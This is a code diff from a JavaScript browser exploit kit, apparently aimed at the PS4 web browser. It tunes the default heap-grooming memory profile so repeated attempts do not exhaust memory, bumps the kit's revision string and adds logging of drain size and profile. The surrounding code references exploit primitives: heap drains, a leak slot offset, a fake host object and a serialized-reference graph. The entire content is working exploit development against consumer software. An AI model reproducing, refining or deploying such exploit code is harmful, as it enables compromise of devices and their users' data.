@@ -16,18 +16,18 @@ const HOLDER_BYTES = 0x40;
 const HX1400_LIGHT_CORE =
   new URLSearchParams(location.search).get("hx1400") === "1";
 
-// Heap profile, chosen with ?mem. Without one the groom uses drain 512 and
-// a carrier that starts small and grows only as far as coverage demands --
-// see CARRIER_CAP below. A fixed profile caps the carrier harder and drains
-// less, which is worth trying when a console keeps missing.
+// Heap profile, chosen with ?mem. The no-parameter default used to be "no
+// profile" (drain 512 x 64 KB = ~32 MB per attempt), which is enough to run a
+// PS4 browser out of system memory after a few attempts. 14.04 matches the
+// tuned run47 profile, so default to that instead; ?mem=1..5 still overrides.
 const HX_MEM_LEVEL = (function () {
   try {
     const q = new URLSearchParams(location.search).get("mem");
-    const n = parseInt(q || (HX1400_LIGHT_CORE ? "2" : "0"), 10);
+    const n = parseInt(q || (HX1400_LIGHT_CORE ? "2" : "5"), 10);
     if (Number.isFinite(n) && n >= 1 && n <= 5) return n;
   } catch (e) {}
 
-  return HX1400_LIGHT_CORE ? 2 : 0;
+  return HX1400_LIGHT_CORE ? 2 : 5;
 })();
 
 const HX_MEM_PROFILES = [
@@ -234,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-7";
+const REVISION = "slopkit-core-8";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -860,7 +860,9 @@ function buildFakeHost() {
 function buildAndStoreGraph() {
   referenceTarget = { marker: 0x51515151, kind: "serialized-reference" };
 
-  emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
+  emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}` +
+    `-profile=${HX_MEM ? HX_MEM.name : "none"}` +
+    `-drainSz=${hex(DRAIN_SIZE)}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
   // run48: the BigInt is load-bearing on 14.04. Without it the clone comes
